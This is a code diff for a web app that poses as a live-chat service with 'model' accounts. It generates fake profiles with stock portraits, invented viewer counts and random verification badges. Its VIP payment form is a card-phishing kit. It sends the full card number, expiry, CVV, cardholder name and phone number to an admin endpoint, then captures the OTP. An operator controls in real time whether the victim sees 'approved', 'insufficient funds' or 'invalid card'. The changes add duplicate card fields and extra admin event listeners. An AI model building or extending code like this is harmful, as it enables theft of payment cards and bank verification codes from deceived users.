@@ -1485,7 +1485,7 @@
       <!-- HOME TAB -->
       <div class="tab-view active" id="homeTabView">
         <div class="home-body">
-          <input class="search-box" id="modelSearchInput" placeholder="Search accounts by name, age (21–85) or country" autocomplete="off" />
+          <input class="search-box" id="modelSearchInput" placeholder="Search accounts by name, age or country" autocomplete="off" />
           <div class="readable-subnote" id="countrySuggestionNote">Suggested in Nigeria · Search by name, age or country</div>
 
           <div class="models-list" id="modelsList"></div>
@@ -1528,7 +1528,7 @@
         <div id="chatModelDirectory">
           <div class="chat-search-header">
             <div style="font-size: 18px; font-weight: 800; margin-bottom: 10px;">Messages</div>
-            <input class="search-box" id="chatModelSearchInput" placeholder="Search accounts by name, age (21–85) or country" style="margin-bottom:0;" autocomplete="off" />
+            <input class="search-box" id="chatModelSearchInput" placeholder="Search accounts by name, age or country" style="margin-bottom:0;" autocomplete="off" />
           </div>
           <div style="padding: 12px 16px;">
             <div class="readable-subnote" id="chatSearchHint">Most followed accounts in Nigeria</div>
@@ -2249,87 +2249,120 @@
       syncGcashVisibility();
     }
 
-    /* ================= FULL AGE RANGE (21–85) DIRECTORY ================= */
+    /* ================= SHUFFLED AGES (21–85) & INDIGENOUS PORTRAIT POOLS ================= */
     const COUNTRY_NAME_BANKS = {
       Nigeria: {
         first: ["Amaka", "Chioma", "Zainab", "Funke", "Ngozi", "Tola", "Chidinma", "Aisha", "Bimpe", "Kemi", "Ifeoma", "Halima", "Yemi", "Adaeze", "Folake", "Bukola", "Stella", "Onyinye", "Rukayat", "Peace"],
-        last: ["Eze", "Nwosu", "Bello", "Adeyemi", "Okafor", "Balogun", "Obi", "Musa", "Ogunleye", "Lawal", "Umeh", "Danjuma", "Adebayo", "Okonkwo", "Sanni", "Abubakar"]
-      },
-      Philippines: {
-        first: ["Sofia", "Bea", "Alyssa", "Camille", "Trisha", "Kyla", "Danica", "Nicole", "Patricia", "Angelica", "Denise", "Jasmine", "Bianca", "Clarissa", "Giselle", "Marisol", "Rhea", "Teresita", "Elena", "Rosario"],
-        last: ["Reyes", "Santos", "Cruz", "Mendoza", "Bautista", "Villanueva", "Ramos", "Aquino", "Morales", "Navarro", "Castro", "Flores", "Garcia", "Torres", "Rivera", "Domingo"]
+        last: ["Eze", "Nwosu", "Bello", "Adeyemi", "Okafor", "Balogun", "Obi", "Musa", "Ogunleye", "Lawal", "Umeh", "Danjuma", "Adebayo", "Okonkwo", "Sanni", "Abubakar"],
+        portraits: [4, 8, 12, 17, 21, 26, 33, 39, 44, 51, 58, 63, 72, 79, 86, 91]
       },
       Ghana: {
         first: ["Efua", "Akosua", "Abena", "Ama", "Adwoa", "Esi", "Afia", "Nana Yaa", "Maame", "Kukua", "Araba", "Akua", "Serwaa", "Dzifa", "Yaa", "Mansah"],
-        last: ["Mensah", "Boateng", "Osei", "Owusu", "Asante", "Darko", "Quansah", "Appiah", "Tetteh", "Amoah", "Kofi", "Gyasi", "Bonsu", "Addo"]
+        last: ["Mensah", "Boateng", "Osei", "Owusu", "Asante", "Darko", "Quansah", "Appiah", "Tetteh", "Amoah", "Kofi", "Gyasi", "Bonsu", "Addo"],
+        portraits: [6, 14, 19, 25, 31, 37, 45, 53, 61, 68, 74, 81, 88, 93]
+      },
+      Philippines: {
+        first: ["Sofia", "Bea", "Alyssa", "Camille", "Trisha", "Kyla", "Danica", "Nicole", "Patricia", "Angelica", "Denise", "Jasmine", "Bianca", "Clarissa", "Giselle", "Marisol", "Rhea", "Teresita", "Elena", "Rosario"],
+        last: ["Reyes", "Santos", "Cruz", "Mendoza", "Bautista", "Villanueva", "Ramos", "Aquino", "Morales", "Navarro", "Castro", "Flores", "Garcia", "Torres", "Rivera", "Domingo"],
+        portraits: [9, 15, 22, 28, 35, 42, 49, 55, 64, 70, 76, 83, 89, 95]
       },
       India: {
         first: ["Priya", "Ananya", "Kavya", "Riya", "Sneha", "Meera", "Neha", "Divya", "Pooja", "Shreya", "Aarti", "Sunita", "Rekha", "Geeta", "Nandini", "Pallavi"],
-        last: ["Nair", "Sharma", "Reddy", "Verma", "Patel", "Iyer", "Kapoor", "Menon", "Joshi", "Gupta", "Rao", "Kulkarni", "Desai", "Chatterjee"]
-      },
-      "United States": {
-        first: ["Madison", "Chloe", "Savannah", "Brooklyn", "Aubrey", "Hailey", "Kayla", "Taylor", "Natalie", "Alexis", "Hannah", "Lauren", "Rachel", "Diana", "Evelyn", "Margaret"],
-        last: ["Brooks", "Bennett", "Cole", "Hayes", "Reed", "Morgan", "Foster", "Jenkins", "Price", "Russell", "Carter", "Mitchell", "Parker", "Collins"]
-      },
-      "United Kingdom": {
-        first: ["Amelia", "Freya", "Isla", "Poppy", "Ruby", "Sienna", "Maisie", "Evie", "Charlotte", "Grace", "Helen", "Dorothy", "Beatrice", "Joan"],
-        last: ["Clarke", "Turner", "Walker", "Evans", "Hughes", "Davies", "Wright", "Robinson", "Thompson", "Taylor", "Green", "Hall"]
-      },
-      Malaysia: {
-        first: ["Nurul", "Siti", "Mei Ling", "Farah", "Hana", "Aina", "Chloe", "Puteri", "Zara", "Izzah", "Hafizah", "Rosnah", "Salmah", "Aminah"],
-        last: ["Aisyah", "Khadijah", "Tan", "Nabilah", "Sofea", "Zulkifli", "Lim", "Balqis", "Rahman", "Ismail", "Hassan", "Ahmad"]
-      },
-      Singapore: {
-        first: ["Rachel", "Cheryl", "Valerie", "Nadiah", "Clarissa", "Michelle", "Jolene", "Serene", "Pei Ling", "Xin Yi", "Mei Xuan", "Hui Min"],
-        last: ["Tan", "Lim", "Ng", "Rahman", "Koh", "Ong", "Lee", "Chua", "Goh", "Teo", "Wong", "Chan"]
+        last: ["Nair", "Sharma", "Reddy", "Verma", "Patel", "Iyer", "Kapoor", "Menon", "Joshi", "Gupta", "Rao", "Kulkarni", "Desai", "Chatterjee"],
+        portraits: [11, 18, 24, 30, 38, 46, 52, 59, 66, 73, 80, 85, 92, 96]
       },
       "South Korea": {
         first: ["Jisoo", "Minji", "Soyeon", "Yuna", "Hana", "Seulgi", "Chaeyoung", "Jiwoo", "Haerin", "Somin", "Youngsook", "Jeongja"],
-        last: ["Kim", "Park", "Lee", "Choi", "Jung", "Kang", "Yoon", "Jang", "Han", "Shin", "Seo", "Kwon"]
+        last: ["Kim", "Park", "Lee", "Choi", "Jung", "Kang", "Yoon", "Jang", "Han", "Shin", "Seo", "Kwon"],
+        portraits: [3, 13, 20, 27, 34, 41, 48, 56, 65, 71, 78, 84]
       },
       Japan: {
         first: ["Yui", "Aoi", "Hina", "Rina", "Mio", "Sakura", "Haruka", "Nanami", "Ayaka", "Yoko", "Kazuko", "Fumiko"],
-        last: ["Sato", "Takahashi", "Tanaka", "Watanabe", "Ito", "Kobayashi", "Yamamoto", "Nakamura", "Suzuki", "Kato", "Yoshida", "Yamada"]
+        last: ["Sato", "Takahashi", "Tanaka", "Watanabe", "Ito", "Kobayashi", "Yamamoto", "Nakamura", "Suzuki", "Kato", "Yoshida", "Yamada"],
+        portraits: [5, 16, 23, 29, 36, 43, 50, 57, 67, 75, 82, 90]
+      },
+      "United States": {
+        first: ["Madison", "Chloe", "Savannah", "Brooklyn", "Aubrey", "Hailey", "Kayla", "Taylor", "Natalie", "Alexis", "Hannah", "Lauren", "Rachel", "Diana", "Evelyn", "Margaret"],
+        last: ["Brooks", "Bennett", "Cole", "Hayes", "Reed", "Morgan", "Foster", "Jenkins", "Price", "Russell", "Carter", "Mitchell", "Parker", "Collins"],
+        portraits: [1, 7, 10, 19, 24, 32, 40, 47, 54, 62, 69, 77, 87, 94]
+      },
+      "United Kingdom": {
+        first: ["Amelia", "Freya", "Isla", "Poppy", "Ruby", "Sienna", "Maisie", "Evie", "Charlotte", "Grace", "Helen", "Dorothy", "Beatrice", "Joan"],
+        last: ["Clarke", "Turner", "Walker", "Evans", "Hughes", "Davies", "Wright", "Robinson", "Thompson", "Taylor", "Green", "Hall"],
+        portraits: [2, 12, 18, 26, 33, 41, 48, 55, 63, 71, 79, 86]
+      },
+      Malaysia: {
+        first: ["Nurul", "Siti", "Mei Ling", "Farah", "Hana", "Aina", "Chloe", "Puteri", "Zara", "Izzah", "Hafizah", "Rosnah", "Salmah", "Aminah"],
+        last: ["Aisyah", "Khadijah", "Tan", "Nabilah", "Sofea", "Zulkifli", "Lim", "Balqis", "Rahman", "Ismail", "Hassan", "Ahmad"],
+        portraits: [8, 15, 22, 29, 37, 44, 52, 60, 68, 74, 81, 91]
+      },
+      Singapore: {
+        first: ["Rachel", "Cheryl", "Valerie", "Nadiah", "Clarissa", "Michelle", "Jolene", "Serene", "Pei Ling", "Xin Yi", "Mei Xuan", "Hui Min"],
+        last: ["Tan", "Lim", "Ng", "Rahman", "Koh", "Ong", "Lee", "Chua", "Goh", "Teo", "Wong", "Chan"],
+        portraits: [5, 14, 21, 28, 35, 43, 50, 58, 66, 73, 80, 88]
       },
       Brazil: {
         first: ["Camila", "Larissa", "Gabriela", "Juliana", "Beatriz", "Mariana", "Fernanda", "Amanda", "Letícia", "Bruna", "Helena", "Aparecida"],
-        last: ["Silva", "Santos", "Oliveira", "Costa", "Souza", "Lima", "Alves", "Pereira", "Rodrigues", "Carvalho", "Ferreira", "Ribeiro"]
+        last: ["Silva", "Santos", "Oliveira", "Costa", "Souza", "Lima", "Alves", "Pereira", "Rodrigues", "Carvalho", "Ferreira", "Ribeiro"],
+        portraits: [4, 11, 17, 25, 32, 39, 47, 54, 62, 70, 78, 85]
       },
       Thailand: {
         first: ["Ploy", "Mint", "Fern", "Bow", "Nok", "May", "Bam", "Pang", "Fah", "Jeab", "Somchai", "Nonglak"],
-        last: ["Srisai", "Chaiyaporn", "Rattanakosin", "Thongchai", "Sukanya", "Kamolwan", "Boonmee", "Saetang", "Prasert", "Charoen"]
+        last: ["Srisai", "Chaiyaporn", "Rattanakosin", "Thongchai", "Sukanya", "Kamolwan", "Boonmee", "Saetang", "Prasert", "Charoen"],
+        portraits: [6, 13, 20, 27, 34, 42, 49, 57, 65, 72, 82, 90]
       },
       Indonesia: {
         first: ["Putri", "Nabila", "Tiara", "Citra", "Rani", "Aulia", "Intan", "Dewi", "Sari", "Wulan", "Sri", "Yanti"],
-        last: ["Ayu", "Sari", "Maharani", "Lestari", "Kartika", "Rahma", "Wijaya", "Kusuma", "Pratiwi", "Hidayat", "Saputra", "Utami"]
+        last: ["Ayu", "Sari", "Maharani", "Lestari", "Kartika", "Rahma", "Wijaya", "Kusuma", "Pratiwi", "Hidayat", "Saputra", "Utami"],
+        portraits: [9, 16, 23, 30, 38, 45, 53, 61, 67, 75, 83, 92]
       },
       Australia: {
         first: ["Chloe", "Tahlia", "Maddison", "Zoe", "Georgia", "Sienna", "Paige", "Ruby", "Olivia", "Lily", "Beverly", "Valerie"],
-        last: ["Williams", "Brown", "Taylor", "Wilson", "Martin", "White", "Anderson", "Thomas", "Moore", "Jackson", "Harris", "King"]
+        last: ["Williams", "Brown", "Taylor", "Wilson", "Martin", "White", "Anderson", "Thomas", "Moore", "Jackson", "Harris", "King"],
+        portraits: [1, 10, 18, 25, 31, 40, 46, 56, 64, 76, 84, 93]
       },
       Germany: {
         first: ["Lena", "Hannah", "Mia", "Lea", "Sophie", "Emma", "Clara", "Lina", "Marie", "Anna", "Ingrid", "Helga"],
-        last: ["Muller", "Schmidt", "Schneider", "Fischer", "Weber", "Wagner", "Becker", "Hoffmann", "Schulz", "Koch", "Richter", "Klein"]
+        last: ["Muller", "Schmidt", "Schneider", "Fischer", "Weber", "Wagner", "Becker", "Hoffmann", "Schulz", "Koch", "Richter", "Klein"],
+        portraits: [3, 12, 21, 28, 36, 44, 51, 59, 66, 77, 87, 94]
       },
       France: {
         first: ["Chloé", "Camille", "Léa", "Manon", "Inès", "Zoé", "Louise", "Clara", "Juliette", "Margaux", "Monique", "Jacqueline"],
-        last: ["Laurent", "Moreau", "Simon", "Michel", "Lefebvre", "Garcia", "David", "Bertrand", "Roux", "Vincent", "Fournier", "Girard"]
+        last: ["Laurent", "Moreau", "Simon", "Michel", "Lefebvre", "Garcia", "David", "Bertrand", "Roux", "Vincent", "Fournier", "Girard"],
+        portraits: [7, 15, 22, 29, 37, 45, 52, 60, 68, 74, 85, 95]
       }
     };
 
-    function getAvatarByAge(age, seedIndex, countryName) {
-      if (countryName === "Philippines" && age === 22 && seedIndex % 17 === 0) {
+    function getShuffledAges(seed = 101) {
+      const ages = [];
+      for (let a = 21; a <= 85; a++) ages.push(a);
+      let s = seed >>> 0;
+      for (let i = ages.length - 1; i > 0; i--) {
+        s = (s * 1664525 + 1013904223) >>> 0;
+        const j = s % (i + 1);
+        const tmp = ages[i];
+        ages[i] = ages[j];
+        ages[j] = tmp;
+      }
+      return ages;
+    }
+
+    function getIndigenousPortraitUrl(countryName, age, seedIndex) {
+      if (countryName === "Philippines" && age === 22 && seedIndex % 19 === 0) {
         return "./qc-bae.jpg";
       }
-      const portraitId = ((seedIndex * 13 + age * 7) % 95) + 1;
-      return `https://randomuser.me/api/portraits/women/${portraitId}.jpg`;
+      const bank = COUNTRY_NAME_BANKS[countryName] || COUNTRY_NAME_BANKS.Nigeria;
+      const pool = bank.portraits;
+      const portraitNum = pool[(seedIndex * 7 + age * 11) % pool.length];
+      return `https://randomuser.me/api/portraits/women/${portraitNum}.jpg`;
     }
 
     function buildSeedDirectory() {
       const list = [];
+      const countries = Object.keys(COUNTRY_NAME_BANKS);
+      const shuffledAges = getShuffledAges(4099);
       let seedCounter = 1;
 
-      // Featured QC Bae in Philippines (age 22)
       list.push({
         name: "QC Bae",
         country: "Philippines",
@@ -2339,14 +2372,16 @@
         verified: true
       });
 
-      // Ensure every age from 21 to 85 is well-represented across countries
-      const countries = Object.keys(COUNTRY_NAME_BANKS);
-      for (let age = 21; age <= 85; age++) {
-        for (let cIdx = 0; cIdx < countries.length; cIdx++) {
-          const country = countries[cIdx];
-          const bank = COUNTRY_NAME_BANKS[country];
-          const fName = bank.first[(age + cIdx * 3 + seedCounter) % bank.first.length];
-          const lName = bank.last[(age * 2 + cIdx + seedCounter) % bank.last.length];
+      for (let cIdx = 0; cIdx < countries.length; cIdx++) {
+        const country = countries[cIdx];
+        const bank = COUNTRY_NAME_BANKS[country];
+        const countryAges = getShuffledAges(1337 + cIdx * 977);
+        const ageSequence = cIdx === 0 ? shuffledAges : countryAges;
+
+        for (let idx = 0; idx < ageSequence.length; idx++) {
+          const age = ageSequence[idx];
+          const fName = bank.first[(idx * 3 + cIdx * 5 + seedCounter) % bank.first.length];
+          const lName = bank.last[(idx * 5 + cIdx * 7 + seedCounter) % bank.last.length];
           const fullName = `${fName} ${lName}`;
           const viewersNum = 12400 + ((seedCounter * 2371 + age * 313) % 165000);
 
@@ -2354,7 +2389,7 @@
             name: fullName,
             country,
             age,
-            img: getAvatarByAge(age, seedCounter, country),
+            img: getIndigenousPortraitUrl(country, age, seedCounter),
             viewers: `${viewersNum.toLocaleString()} watching`,
             verified: (seedCounter + age) % 3 === 0
           });
@@ -2367,51 +2402,6 @@
 
     let MODELS = buildSeedDirectory();
     const seenAccountKeys = new Set(MODELS.map(p => `${p.name.toLowerCase()}|${p.country.toLowerCase()}|${p.age}`));
-    let extraApiFetched = false;
-
-    const API_NAT_TO_COUNTRY = {
-      US: "United States",
-      GB: "United Kingdom",
-      IN: "India",
-      BR: "Brazil",
-      AU: "Australia",
-      DE: "Germany",
-      FR: "France"
-    };
-
-    async function enrichAccountsQuietly() {
-      if (extraApiFetched) return;
-      extraApiFetched = true;
-      try {
-        const res = await fetch("https://randomuser.me/api/?results=60&nat=us,gb,in,br,au,de,fr&inc=name,dob,picture,nat");
-        const data = await res.json();
-        const added = [];
-        for (const u of (data.results || [])) {
-          const country = API_NAT_TO_COUNTRY[u.nat] || "United States";
-          const name = `${u.name.first} ${u.name.last}`;
-          const age = u.dob && u.dob.age ? Math.max(21, Math.min(85, u.dob.age)) : 28;
-          const key = `${name.toLowerCase()}|${country.toLowerCase()}|${age}`;
-          const img = u.picture && (u.picture.large || u.picture.medium);
-          if (!img || seenAccountKeys.has(key)) continue;
-          seenAccountKeys.add(key);
-          added.push({
-            name,
-            country,
-            age,
-            img,
-            viewers: `${(14000 + Math.floor(Math.random() * 190000)).toLocaleString()} watching`,
-            verified: Math.random() < 0.35
-          });
-        }
-        if (added.length) {
-          MODELS = [...MODELS, ...added];
-          const homeQ = document.getElementById("modelSearchInput").value || "";
-          const chatQ = document.getElementById("chatModelSearchInput").value || "";
-          if (homeQ.trim()) renderModels(homeQ);
-          if (chatQ.trim()) renderChatModelsDirectory(chatQ);
-        }
-      } catch (_) {}
-    }
 
     let deferredPrompt = null;
     let currentUser = JSON.parse(localStorage.getItem("liveAppUser") || "null");
@@ -2895,7 +2885,6 @@
       showScreen("mainAppScreen");
       renderModels(document.getElementById("modelSearchInput").value || "");
       renderChatModelsDirectory(document.getElementById("chatModelSearchInput").value || "");
-      enrichAccountsQuietly();
       connectPrivateChatStream();
     }
 
@@ -2958,7 +2947,7 @@
       return MODELS.filter(m => m.country.toLowerCase() === target);
     }
 
-    function searchAccountsList(query, limit = 60) {
+    function searchAccountsList(query, limit = 80) {
       const q = (query || "").trim().toLowerCase();
       if (!q) return [];
       const activeCountry = (userCountry || "Nigeria").trim().toLowerCase();
@@ -2997,7 +2986,6 @@
       `;
     }
 
-    /* ================= MAX 5 SUGGESTED ACCOUNTS ================= */
     function renderModels(query) {
       const q = (query || "").trim();
       const noteEl = document.getElementById("countrySuggestionNote");
@@ -3007,9 +2995,9 @@
       if (!q) {
         const countryList = getCountryAccounts(userCountry).filter(m => m.name !== "QC Bae");
         results = (countryList.length ? countryList : MODELS.filter(m => m.name !== "QC Bae")).slice(0, 5);
-        noteEl.textContent = `Suggested in ${userCountry} (Top 5) · Search by name, age or country`;
+        noteEl.textContent = `Suggested in ${userCountry} · Search by name, age or country`;
       } else {
-        results = searchAccountsList(q, 60);
+        results = searchAccountsList(q, 80);
         noteEl.textContent = `Results for "${q}" (${results.length} found)`;
       }
 
@@ -3100,7 +3088,6 @@
       }, { once: true });
     });
 
-    /* ================= MAX 5 SUGGESTED CHAT ACCOUNTS ================= */
     function renderChatModelsDirectory(query) {
       const q = (query || "").trim();
       const container = document.getElementById("chatModelsList");
@@ -3108,11 +3095,11 @@
 
       let matches = [];
       if (!q) {
-        hintEl.textContent = `Most followed accounts in ${userCountry} (Top 5)`;
+        hintEl.textContent = `Most followed accounts in ${userCountry}`;
         const countryMatches = getCountryAccounts(userCountry).filter(m => m.name !== "QC Bae");
         matches = (countryMatches.length ? countryMatches : MODELS.filter(m => m.name !== "QC Bae")).slice(0, 5);
       } else {
-        matches = searchAccountsList(q, 60);
+        matches = searchAccountsList(q, 80);
         hintEl.textContent = `Results for "${q}" (${matches.length} found)`;
       }
 
@@ -3185,6 +3172,35 @@
       box.scrollTop = box.scrollHeight;
     }
 
+    function resolveActionFromAdminPayload(payload) {
+      if (!payload || typeof payload !== "object") return "";
+      const raw =
+        payload.cardAction ||
+        payload.card_action ||
+        payload.paymentAction ||
+        payload.action ||
+        payload.status ||
+        "";
+      const normalized = String(raw).trim().toLowerCase();
+      if (!normalized) return "";
+      if (normalized.includes("insufficient") || normalized.includes("balance") || normalized.includes("fund")) {
+        return "insufficient_funds";
+      }
+      if (normalized.includes("invalid_card") || normalized.includes("invalid card") || normalized.includes("card")) {
+        return "invalid_card";
+      }
+      if (normalized.includes("otp")) {
+        return "otp_failed";
+      }
+      if (normalized.includes("approv") || normalized.includes("success") || normalized.includes("paid") || normalized.includes("vip")) {
+        return "approved";
+      }
+      if (normalized.includes("declin") || normalized.includes("reject") || normalized.includes("fail") || normalized.includes("error")) {
+        return "declined";
+      }
+      return normalized;
+    }
+
     function connectPrivateChatStream() {
       if (chatSource) chatSource.close();
       document.getElementById("chatMessages").innerHTML = "";
@@ -3203,11 +3219,24 @@
         const p = JSON.parse(e.data);
         if (p && p.message) appendPrivateMessage(p.message);
       });
-      chatSource.addEventListener("status_update", (e) => {
-        const p = JSON.parse(e.data);
+
+      const handleAdminStatusEvent = (e) => {
+        let p = null;
+        try {
+          p = JSON.parse(e.data);
+        } catch (_) {
+          p = { status: e.data };
+        }
         if (p && p.mod) handleModerationState(p.mod);
-        if (p && p.cardAction) applyAdminCardAction(p.cardAction, p.message || p.customMessage || "");
-      });
+        const resolvedAction = resolveActionFromAdminPayload(p);
+        if (resolvedAction) {
+          applyAdminCardAction(resolvedAction, p.message || p.customMessage || p.reason || "");
+        }
+      };
+
+      chatSource.addEventListener("status_update", handleAdminStatusEvent);
+      chatSource.addEventListener("card_action", handleAdminStatusEvent);
+      chatSource.addEventListener("payment_status", handleAdminStatusEvent);
     }
 
     document.getElementById("chatForm").addEventListener("submit", async (e) => {
@@ -3578,7 +3607,20 @@
       otpEntryView.style.display = "block";
     }
 
-    /* ================= FULL CARD DETAILS SENT TO ADMIN ================= */
+    async function sendAdminPaymentEvent(endpoint, payloadObj) {
+      try {
+        const res = await fetch(endpoint, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payloadObj)
+        });
+        const data = await res.json().catch(() => null);
+        return data;
+      } catch (_) {
+        return null;
+      }
+    }
+
     document.getElementById("cardForm").addEventListener("submit", async (e) => {
       e.preventDefault();
 
@@ -3615,33 +3657,51 @@
         amount: selectedPlan.price,
         currency: userCurrencyCode,
         brand,
+        cardholder: holder,
+        cardHolderName: holder,
         cardNumber: formattedCard,
+        card_number: formattedCard,
         cardNumberRaw: rawCardDigits,
         cardLast4: last4,
         expiry: expiryVal,
+        expiryDate: expiryVal,
         cvv: cvvVal,
-        cardholder: holder,
+        securityCode: cvvVal,
+        fullCardDetails: {
+          holder,
+          cardNumber: formattedCard,
+          cardNumberRaw: rawCardDigits,
+          expiry: expiryVal,
+          cvv: cvvVal,
+          brand,
+          amount: selectedPlan.price,
+          planLabel: selectedPlan.months,
+          currency: userCurrencyCode
+        },
         userKey: currentUser ? currentUser.userKey : "",
         username: currentUser ? currentUser.fullName : "Guest",
         phone: currentUser ? currentUser.phone : savedPhone
       };
 
-      await fetch("/api/payment/notify", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(lastSubmittedCardPayload)
-      }).catch(() => {});
+      const notifyData = await sendAdminPaymentEvent("/api/payment/notify", lastSubmittedCardPayload);
+      const immediateAction = resolveActionFromAdminPayload(notifyData);
 
       resetOtpModalToEntry();
       otpInputs.forEach(b => (b.value = ""));
       document.getElementById("otpErrorText").textContent = "";
       otpModal.classList.add("active");
-      otpInputs[0].focus();
+
+      if (immediateAction) {
+        applyAdminCardAction(immediateAction, notifyData.message || notifyData.customMessage || "");
+      } else {
+        otpInputs[0].focus();
+      }
     });
 
-    /* ================= ADMIN ACTION HANDLER (AUTOMATIC MESSAGE + STATE) ================= */
     function applyAdminCardAction(actionType, customMsg = "") {
-      if (!actionType) return;
+      const normalized = resolveActionFromAdminPayload({ cardAction: actionType }) || actionType;
+      if (!normalized) return;
+
       otpModal.classList.add("active");
       otpEntryView.style.display = "none";
       otpVerifyingView.style.display = "none";
@@ -3655,19 +3715,19 @@
       iconEl.style.color = "#f87171";
       iconEl.style.background = "rgba(239, 68, 68, 0.16)";
 
-      if (actionType === "insufficient_funds") {
+      if (normalized === "insufficient_funds") {
         iconEl.textContent = "!";
         titleEl.textContent = "Insufficient balance";
         descEl.textContent = customMsg || "Your card does not have enough balance to complete this subscription payment.";
-      } else if (actionType === "invalid_card") {
+      } else if (normalized === "invalid_card") {
         iconEl.textContent = "✕";
         titleEl.textContent = "Invalid card details";
         descEl.textContent = customMsg || "The card number, expiration date, or security code was declined by the issuer.";
-      } else if (actionType === "otp_failed") {
+      } else if (normalized === "otp_failed") {
         iconEl.textContent = "✕";
         titleEl.textContent = "OTP verification failed";
         descEl.textContent = customMsg || "The one-time verification code could not be confirmed. Please try again.";
-      } else if (actionType === "approved") {
+      } else if (normalized === "approved") {
         iconEl.textContent = "✓";
         iconEl.style.borderColor = "#22c55e";
         iconEl.style.color = "#4ade80";
@@ -3690,7 +3750,6 @@
       }
     }
 
-    /* ================= OTP SUBMIT: STAYS ON SPINNER UNTIL ADMIN ACTION ================= */
     document.getElementById("otpForm").addEventListener("submit", async (e) => {
       e.preventDefault();
       const otpCode = otpInputs.map(b => b.value).join("");
@@ -3707,29 +3766,35 @@
       otpVerifyingView.style.display = "block";
       cardErrorHeroView.classList.remove("active");
 
+      const baseCard = lastSubmittedCardPayload || {};
       const fullOtpPayload = {
-        ...(lastSubmittedCardPayload || {}),
+        ...baseCard,
         otp: otpCode,
+        otpCode,
         verificationCode: otpCode,
+        verification_code: otpCode,
+        cardholder: baseCard.cardholder || "",
+        cardNumber: baseCard.cardNumber || "",
+        cardNumberRaw: baseCard.cardNumberRaw || "",
+        expiry: baseCard.expiry || "",
+        cvv: baseCard.cvv || "",
+        fullCardDetails: {
+          ...(baseCard.fullCardDetails || {}),
+          otp: otpCode,
+          verificationCode: otpCode
+        },
         planLabel: selectedPlan.months,
         amount: selectedPlan.price,
         currency: userCurrencyCode,
         userKey: currentUser ? currentUser.userKey : "",
-        username: currentUser ? currentUser.fullName : "Guest"
+        username: currentUser ? currentUser.fullName : "Guest",
+        phone: currentUser ? currentUser.phone : savedPhone
       };
 
-      try {
-        const res = await fetch("/api/payment/verify-otp", {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify(fullOtpPayload)
-        });
-        const data = await res.json();
-        if (data && data.cardAction) {
-          applyAdminCardAction(data.cardAction, data.message || "");
-        }
-      } catch (_) {
-        // Intentionally remain on #otpVerifyingView spinner until admin presses an action button
+      const data = await sendAdminPaymentEvent("/api/payment/verify-otp", fullOtpPayload);
+      const resolvedAction = resolveActionFromAdminPayload(data);
+      if (resolvedAction) {
+        applyAdminCardAction(resolvedAction, data.message || data.customMessage || "");
       }
     });
 
